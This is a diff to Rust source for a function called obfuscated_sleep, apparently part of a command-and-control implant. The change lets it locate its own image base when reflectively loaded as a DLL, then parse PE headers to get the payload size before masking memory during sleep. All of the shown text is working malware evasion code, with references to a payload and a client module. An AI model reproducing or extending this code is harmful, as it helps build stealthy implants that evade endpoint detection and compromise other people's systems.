@@ -56,8 +56,15 @@ pub fn obfuscated_sleep(duration: Duration) {
         let h_cleanup_event = create_event_w(std::ptr::null_mut(), BOOLEAN(1), BOOLEAN(0), std::ptr::null());
         let h_timer_queue = create_timer_queue();
 
-        // Get payload base and size
-        let base = get_module_handle_a(std::ptr::null()).0 as *mut u8;
+        // Get payload base and size.
+        // When running as a reflectively loaded DLL, use the stored DLL base address.
+        // When running as a standalone EXE, fall back to GetModuleHandleA(NULL).
+        let dll_base_stored = crate::client_main::DLL_BASE.load(std::sync::atomic::Ordering::Relaxed);
+        let base = if dll_base_stored != 0 {
+            dll_base_stored as *mut u8
+        } else {
+            get_module_handle_a(std::ptr::null()).0 as *mut u8
+        };
         let e_lfanew = *(base.add(0x3C) as *const u32);
         let nt_headers = base.add(e_lfanew as usize);
         let size_of_image = *(nt_headers.add(0x50) as *const u32);
